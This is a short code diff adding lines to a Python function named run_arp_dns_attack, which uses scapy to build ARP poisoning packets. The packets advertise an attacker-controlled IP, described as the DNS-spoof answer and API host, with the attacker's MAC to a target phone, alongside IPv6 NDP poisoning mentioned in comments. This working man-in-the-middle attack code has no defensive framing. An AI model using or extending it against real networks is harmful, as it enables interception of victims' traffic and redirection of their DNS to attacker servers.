@@ -255,6 +255,30 @@ def run_arp_dns_attack(
                 **arp_fields,
             ),
         ]
+        # Advertise Kali's own attack IP (DNS-spoof answer / API host) to the
+        # target so the phone's ARP entry for it is populated/refreshed without
+        # waiting for a failed neighbor cache entry to expire.
+        if params.vps_ip:
+            poisons[ip].extend(
+                [
+                    scapy["Ether"](src=attacker_mac, dst=mac)
+                    / scapy["ARP"](
+                        op=1,
+                        psrc=params.vps_ip,
+                        pdst=ip,
+                        hwdst=mac,
+                        hwsrc=attacker_mac,
+                    ),
+                    scapy["Ether"](src=attacker_mac, dst=broadcast)
+                    / scapy["ARP"](
+                        op=1,
+                        psrc=params.vps_ip,
+                        pdst=ip,
+                        hwdst="00:00:00:00:00:00",
+                        hwsrc=attacker_mac,
+                    ),
+                ]
+            )
         # IPv6 NDP poison for the phone's default router link-local address:
         # makes the phone send IPv6 DNS queries to Kali's MAC instead of the
         # router's MAC, so the IPv6 DNS spoofer below can answer them.
